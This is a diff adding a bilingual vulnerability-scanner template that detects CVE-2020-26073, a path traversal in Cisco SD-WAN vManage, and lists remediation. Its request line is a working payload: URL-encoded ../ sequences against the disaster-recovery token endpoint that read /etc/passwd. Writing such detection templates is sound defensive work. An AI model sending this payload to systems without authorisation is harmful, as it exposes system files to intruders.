@@ -1,0 +1,53 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-vmanage-drtoken-traversal
+CVEId: "CVE-2020-26073"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/dataservice/disasterrecovery/download/token/%2E%2E%2F%2E%2E%2F%2E%2E%2F%2Fetc%2Fpasswd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "token 路径 URL 编码穿越，文件内容随异常输出"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: regex
+    Content: "root:.*:0:0:"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 83
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: [java]
+Tags: [traversal, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "Cisco SD-WAN vManage 路径穿越任意文件读取"
+    Description: |
+      Cisco SD-WAN vManage /dataservice/disasterrecovery/download/token/ 接口对路径未归一化（CVE-2020-26073），URL 编码 ../ 可穿越读取任意文件，内容随异常信息输出。
+      判定依据：响应回显 /etc/passwd 的 root:...:0:0 固定格式；接口正常返回 JSON 令牌，出现 passwd 内容即证明穿越，误报率低。
+    Solution: |
+      升级 vManage；对下载路径做白名单与归一化。
+  en:
+    Name: "Cisco SD-WAN vManage Path Traversal File Read"
+    Description: |
+      The /dataservice/disasterrecovery/download/token/ endpoint of vManage lacks path normalization (CVE-2020-26073); URL-encoded ../ reads arbitrary files whose content is emitted in the error output.
+      Detection: the response echoes the fixed root:...:0:0 line of /etc/passwd; the endpoint normally returns a JSON token.
+    Solution: |
+      Upgrade vManage; whitelist and normalize download paths.
